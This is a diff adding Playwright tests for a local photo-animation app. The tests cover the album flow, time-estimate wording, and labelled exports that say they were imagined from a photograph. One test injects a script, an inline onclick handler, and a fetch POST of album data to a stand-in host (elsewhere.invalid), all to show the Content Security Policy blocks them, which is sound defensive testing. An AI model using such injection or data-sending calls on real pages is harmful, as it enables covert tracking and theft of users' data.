+    drag(page, "dragover", [("c.jpg", jpeg((7, 7, 7)))])
+    drag(page, "drop", [("c.jpg", jpeg((7, 7, 7)))])
+    rv.modal_button("Skip").click()
+    expect(rv.prints).to_have_count(4)
+    # Direct: faces, a person card, a suggestion, every kind of choice
+    server.seed_faces(pid, [{"name": "Mom", "l": 16, "t": 20, "w": 17, "h": 22}])
+    rv.open(pid)
+    page.locator(".face").click()
+    expect(page.locator(".person-card")).to_have_count(1)
+    page.locator("#suggest").click()
+    expect(page.locator("#scene")).to_have_value(browser_server.SUGGESTION)
+    page.locator('[data-occ="Christmas morning"]').click()
+    page.locator('[data-era="Kodachrome 60s–70s"]').click()
+    page.locator('[data-engine="restore"]').click()
+    page.locator('[data-engine="sketch"]').click()
+    page.locator('[data-takes="2"]').click()
+    # developing, the takes drawer, a recipe card, keeping
+    page.locator("#scene").fill("she looks up holdtake")
+    rv.imagine()
+    rv.wait_developing()
+    server.release()
+    rv.wait_takes(2)
+    rv.takes.first.locator("[data-recipe]").click()
+    rv.modal.wait_for()
+    rv.modal_button("Close").click()
+    rv.takes.first.hover()
+    rv.takes.first.click()
+    page.locator("#keep").click()
+    expect(rv.toast).to_have_text("Kept. The print is live — the original stays untouched.")
+    rv.print_(pid).hover()          # the live clip plays
+    page.wait_for_function("id => document.querySelector(`[data-print='${id}'] video`).readyState >= 1", arg=pid)
+    # a kept print: how it was made, then removing it and the question about the original
+    rv.open(pid)
+    page.locator("#kept-recipe").click()
+    rv.modal_button("Close").click()
+    page.locator("#remove-photo").click()
+    rv.modal_button("Remove").click()
+    expect(rv.modal.locator(".modal-title")).to_have_text("Delete the original too?")
+    rv.modal_button("Keep the original safe").click()
+    expect(rv.prints).to_have_count(3)
+
+    assert rv.csp_violations == []
+    assert not rv.blocked and rv.requests_elsewhere() == []
+    paths = {u[len(server.url):] for u in rv.request_urls if u.startswith(server.url)}
+    for kind in ("/", "/tokens.css", "/fonts.css", "/fonts/", "/api/photos", "/api/photos/bulk", "/media/thumbs/",
+                 "/media/originals/", "/media/clips/", "/api/batches/"):
+        assert any(p == kind or (kind.endswith("/") and len(kind) > 1 and p.startswith(kind)) for p in paths), kind
+    assert len(rv.request_urls) > 30
+    # nothing in the page is wired up with an inline handler or a javascript: link
+    assert page.evaluate("""() => [...document.querySelectorAll('*')].flatMap(el => [...el.attributes]
+        .filter(a => /^on/i.test(a.name) || /^\\s*javascript:/i.test(a.value)).map(a => a.name))""") == []
+
+
+def test_the_policy_is_enforced_by_the_browser(rv):
+    """The other tests see no violations; this one shows a violation would be seen, and
+    that the policy stops what it is there to stop."""
+    page = rv.page
+    rv.expected_csp += ["script-src-elem", "script-src-attr", "img-src", "connect-src", "frame-src", "style-src-elem"]
+    rv.allow_console(r"Content Security Policy|Content-Security-Policy")
+    page.evaluate("""() => {
+      const s = document.createElement('script'); s.textContent = 'window.__injected = 1'; document.body.append(s);
+      document.body.insertAdjacentHTML('beforeend', '<button id="probe" onclick="window.__clicked = 1">x</button>');
+      document.querySelector('#probe').click();
+      new Image().src = 'https://elsewhere.invalid/pixel.png';
+      fetch('https://elsewhere.invalid/collect', {method: 'POST', body: 'album'}).catch(() => {});
+      const l = document.createElement('link'); l.rel = 'stylesheet'; l.href = 'https://elsewhere.invalid/x.css'; document.head.append(l);
+      const f = document.createElement('iframe'); f.src = 'https://elsewhere.invalid/'; document.body.append(f);
+    }""")
+    want = {"script-src-elem", "script-src-attr", "img-src", "connect-src", "style-src-elem", "frame-src"}
+    deadline = time.monotonic() + TIMEOUT_MS / 1000
+    while {v["directive"] for v in rv.csp_violations} != want and time.monotonic() < deadline:
+        page.wait_for_timeout(50)
+    assert {v["directive"] for v in rv.csp_violations} == want
+    assert page.evaluate("[window.__injected, window.__clicked]") == [None, None]
+    # Refused before anything was sent: the browser notes each attempt as a request that
+    # failed on the policy, and none of them got as far as the network (rv.blocked).
+    assert rv.blocked == []
+    refused = {u for u, why in rv.request_failures if "csp" in why.lower()}
+    assert set(rv.requests_elsewhere()) <= refused, (rv.requests_elsewhere(), rv.request_failures)
+    rv.request_urls[:] = [u for u in rv.request_urls if u not in refused]
+    page.locator("#probe").evaluate("b => b.remove()")
+
+
+# ------------------------------------------------------------------ honest time estimates
+
+
+def test_eta_wording_is_the_handoffs_and_says_when_it_is_a_guess(rv):
+    """The line under the developing print, for each thing the server can say about a number."""
+    eta = lambda *args: rv.page.evaluate("args => fmtEta(...args)", list(args))
+    assert eta(240, "observed", False) == "ABOUT 4 MINUTES ON YOUR MACHINE"          # the handoff's two lines
+    assert eta(60, "observed", True) == "ABOUT A MINUTE IN THE CLOUD"
+    assert eta(240, "guess", False) == "ABOUT 4 MINUTES — A GUESS UNTIL THE FIRST ONE IS DONE"
+    assert eta(60, "guess", True) == "ABOUT A MINUTE — A GUESS UNTIL THE FIRST ONE IS DONE"
+    assert eta(200, "scaled", False) == "ABOUT 3 MINUTES ON YOUR MACHINE — WORKED OUT FROM OTHER SETTINGS"
+    assert eta(20, "observed", False) == "UNDER A MINUTE ON YOUR MACHINE"
+    assert eta(5, "guess", False) == "UNDER A MINUTE — A GUESS UNTIL THE FIRST ONE IS DONE"
+    assert eta(89, "observed", False) == "ABOUT A MINUTE ON YOUR MACHINE"
+    assert eta(720, None, False) == "ABOUT 12 MINUTES ON YOUR MACHINE"               # an older server: no basis
+    assert eta(None, "guess", False) == ""
+
+
+def test_first_take_says_the_model_is_loading_and_later_ones_are_timed_from_it(rv):
+    page, server = rv.page, rv.server
+    pid = rv.upload("first of the day")
+    rv.open(pid)
+    # nothing has been made on this server yet, and the page says so before anything is queued
+    expect(rv.preflight).to_contain_text("Expect about 5 minutes in all, including loading the model, which "
+                                         "happens only once. That is a guess until the first take is done.")
+    page.locator("#scene").fill("the kettle steams holdload")
+    page.locator('[data-takes="2"]').click()
+    batch = rv.imagine()
+    rv.wait_developing("LOADING THE MODEL")
+    detail = page.locator("#dev-detail-text")
+    expect(detail).to_have_text(re.compile(
+        r"^TAKE 1 OF 2 · LOADING THE MODEL — SLOWER ONLY THIS ONCE · "
+        r"ABOUT [89] MINUTES — A GUESS UNTIL THE FIRST ONE IS DONE$"))
+    told = rv.api(f"/api/batches/{batch['batch_id']}")
+    assert told["eta_basis"] == "guess" and 0 < told["eta_load_seconds"] <= 60
+    assert [t["status"] for t in told["takes"]] == ["loading_model", "queued"]
+    # no spinner, no new chrome: the same overlay, the same two links
+    expect(rv.dev.locator("button")).to_have_text(["CLOSE — IT KEEPS DEVELOPING", "STOP MAKING THIS"])
+    assert rv.dev.locator("svg, canvas, [class*=spin]").count() == 0
+
+    server.release()
+    rv.wait_takes(2)
+    first, second = (json.loads(r["timings"])["stages"] for r in server.rows(
+        "SELECT timings FROM clips WHERE batch_id=? ORDER BY created_at, rowid", (batch["batch_id"],)))
+    assert first["loading_model"] > 0 and "loading_model" not in second  # only the first take paid for it
+
+    # the model is loaded and takes like these have finished here: no guess, no loading
+    server.hold_again()
+    page.locator("#close-drawer").click()
+    page.locator("#scene").fill("the kettle steams again holdtake")
+    page.locator('[data-takes="1"]').click()
+    page.locator('[data-takes="2"]').click()   # asks the pre-flight check again
+    expect(rv.preflight).to_have_text(
+        "2 takes at these settings need about 5.7 GB of graphics memory each (they're made one "
+        "at a time); you have 7.5 GB free of 8.0 GB. Expect about a minute in all.")
+    batch = rv.imagine()
+    rv.wait_developing()
+    expect(detail).to_have_text("TAKE 1 OF 2 · GENERATING 50% · UNDER A MINUTE ON YOUR MACHINE")
+    told = rv.api(f"/api/batches/{batch['batch_id']}")
+    assert (told["eta_basis"], told["eta_load_seconds"]) == ("observed", 0) and told["eta_seconds"] >= 10
+    server.release()
+    rv.wait_takes(2)
+
+
+# ------------------------------------------------------------------ a labelled copy
+
+
+def keep_a_take(rv, caption: str) -> tuple[str, str]:
+    """A photo with one kept clip, back on the album. Returns (photo id, clip id)."""
+    pid = rv.upload(caption)
+    (clip,) = rv.make_takes(pid, 1)
+    rv.takes.first.click()
+    rv.page.locator("#keep").click()
+    expect(rv.toast).to_have_text("Kept. The print is live — the original stays untouched.")
+    return pid, clip
+
+
+def what_ffmpeg_says(path) -> str:
+    done = subprocess.run([browser_server.ffmpeg_exe(), "-nostdin", "-hide_banner", "-i", str(path)],
+                          capture_output=True, stdin=subprocess.DEVNULL, timeout=60)
+    return done.stderr.decode("utf-8", errors="replace")
+
+
+def test_save_a_copy_downloads_a_labelled_file(rv):
+    page, server = rv.page, rv.server
+    pid, clip = keep_a_take(rv, 'grandma\'s "kitchen" — été')
+    stored = server.clip_path(clip).read_bytes()
+    exports = lambda: [u.split("/export")[1] for u in rv.request_urls if "/export" in u]
+
+    rv.open(pid)
+    link = page.locator("#save-copy")
+    expect(link).to_have_text("SAVE A COPY")
+    expect(page.locator("#kept-recipe ~ button")).to_have_text(
+        ["SAVE A COPY", "DISCARD THE LIVE IMAGINING", "REMOVE FROM THE SHOEBOX"])
+    link.click()
+    rv.modal.wait_for()
+    expect(rv.modal.locator(".modal-title")).to_have_text("Save a copy")
+    expect(rv.modal).to_contain_text("The copy says it was imagined from a photograph. You can leave the "
+                                     "visible line off; the file still says so inside.")
+    expect(rv.modal.locator("button")).to_have_text([
+        "Show “imagined from a photograph” in the corner", "Video (MP4)", "Looping GIF", "Not now"])
+    mark = rv.modal.locator("#copy-mark")
+    expect(mark).to_have_attribute("aria-pressed", "true")
+
+    # Not now: nothing is asked of the server
+    rv.modal_button("Not now").click()
+    expect(rv.modal).to_have_count(0)
+    assert exports() == []
+
+    # the video, with the visible line (the default)
+    link.click()
+    with page.expect_download() as got:
+        rv.modal_button("Video (MP4)").click()
+    marked = got.value
+    assert marked.suggested_filename == "grandma's kitchen — été.mp4"
+    assert marked.url.startswith("blob:" + server.url)   # handed over by this page, from this server
+    expect(rv.toast).to_have_text("The copy is ready. It says, inside and in the corner, that it was "
+                                  "imagined from a photograph.")
+    assert exports() == ["?format=mp4&mark=1"]
+    report = what_ffmpeg_says(marked.path())
+    assert "AI-generated imagining made with Reverie — not recovered footage" in report
+    assert "made with Reverie from a still photograph" in report
+    assert re.search(r"title\s+: grandma's \"kitchen\" — été", report)
+    assert "Video: h264" in report and "64x48" in report
+    expect(link).to_be_focused()
+
+    # the same without the visible line: the file still says so inside
+    link.click()
+    rv.modal.locator("#copy-mark").click()
+    expect(rv.modal.locator("#copy-mark")).to_have_attribute("aria-pressed", "false")
+    expect(rv.modal.locator("#copy-mark")).not_to_have_class(re.compile(r"\bon\b"))
+    with page.expect_download() as got:
+        rv.modal_button("Video (MP4)").click()
+    plain = got.value
+    expect(rv.toast).to_have_text("The copy is ready. Inside, the file says it was imagined from a photograph.")
+    assert exports()[-1] == "?format=mp4&mark=0"
+    assert "AI-generated imagining made with Reverie" in what_ffmpeg_says(plain.path())
+    assert Path(plain.path()).read_bytes() != Path(marked.path()).read_bytes()
+
+    # a GIF always shows the line, whatever the choice says
+    link.click()
+    expect(rv.modal.locator("#copy-mark")).to_have_attribute("aria-pressed", "true")   # each time starts with it on
+    expect(rv.modal).to_contain_text("A GIF always shows the line. It has nowhere else to say it.")
+    rv.modal.locator("#copy-mark").click()
+    with page.expect_download() as got:
+        rv.modal_button("Looping GIF").click()
+    gif = got.value
+    assert gif.suggested_filename == "grandma's kitchen — été.gif"
+    assert exports()[-1] == "?format=gif&mark=1"
+    assert Path(gif.path()).read_bytes()[:6] == b"GIF89a"
+    expect(rv.toast).to_have_text("The copy is ready. It shows that it was imagined from a photograph.")
+
+    # the kept clip itself is untouched, and the page loaded nothing it shouldn't
+    assert server.clip_path(clip).read_bytes() == stored
+    assert rv.csp_violations == [] and rv.requests_elsewhere() == []
+    assert page.evaluate("document.querySelectorAll('a[download]').length") == 0
+
+    # a photo with no kept clip has nothing to copy
+    rv.back_to_album()
+    rv.open(rv.upload("just a photo"))
+    expect(page.locator("#save-copy")).to_have_count(0)
+
+
+def test_save_a_copy_says_why_when_it_cannot(rv):
+    page, server = rv.page, rv.server
+    pid, clip = keep_a_take(rv, "the dock")
+    rv.open(pid)
+    server.clip_path(clip).unlink()   # the file went missing behind the app's back
+    rv.allow_console(r"status of 404")
+    page.locator("#save-copy").click()
+    with page.expect_response(lambda r: "/export" in r.url) as info:
+        rv.modal_button("Looping GIF").click()
+    assert info.value.status == 404
+    expect(rv.toast).to_have_text("This clip's file is missing from this computer, so a copy can't be made.")
+    expect(page.locator("#save-copy")).to_be_focused()
+    rv.assert_no_raw_exception_text()
+
